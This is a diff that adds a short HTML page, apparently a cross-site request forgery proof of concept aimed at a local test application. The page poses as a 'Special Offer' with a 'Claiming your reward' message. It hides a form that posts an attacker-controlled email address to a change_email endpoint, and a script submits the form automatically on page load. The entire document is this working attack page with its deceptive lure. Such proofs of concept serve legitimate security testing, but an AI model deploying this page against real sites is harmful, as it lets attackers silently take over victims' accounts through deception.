@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Special Offer</title>
+</head>
+<body>
+    <h1>Claiming your reward...</h1>
+    <form id="csrfAttack" action="http://localhost:8000/index.php?action=change_email" method="POST">
+        <input type="hidden" name="email" value="attacker@evil.test">
+    </form>
+    <script>
+        document.getElementById('csrfAttack').submit();
+    </script>
+</body>
+</html>
